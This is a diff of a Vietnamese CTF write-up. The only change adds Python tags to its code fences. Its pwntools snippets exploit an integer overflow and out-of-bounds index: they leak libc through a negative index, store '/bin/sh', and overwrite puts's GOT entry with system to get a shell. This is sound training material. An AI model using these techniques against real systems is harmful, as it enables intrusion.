@@ -36,7 +36,7 @@ _**-> Interger Overflow + Out of bounds**_
 - Đọc kĩ thì em thấy chỉ có option 4 là sử dụng hàm puts, với tham số là biến note. Vậy em có thể ghi vào biến note chuỗi `/bin/sh\0` rồi ghi đè đè GOT hàm puts thành hàm system, sau đó chọn option 4 để thực thi system. 
 
 ### Leak libc và tính libc base
-```
+```py
 p.sendlineafter(b'lua chon> ',b'2')
 p.sendlineafter(b'vi tri: ',b'-15')
 
@@ -51,13 +51,13 @@ libc.address = libc_leak - 0x60100
 - Em truy cập ngược lên và in ra được địa chỉ libc của hàm printf, rồi từ đó tính được offset libc base
 
 ### Ghi biến note
-```
+```py
 p.sendlineafter(b'lua chon> ',b'3')
 p.sendlineafter(b'loi nhan: ',b'/bin/sh\0')
 ```
 
 ### Ghi đè GOT hàm puts và thực thi system
-```
+```py
 p.sendlineafter(b'lua chon> ',b'1')
 p.sendlineafter(b'vi tri: ', b'-16')
 print(hex(libc.sym['system']))
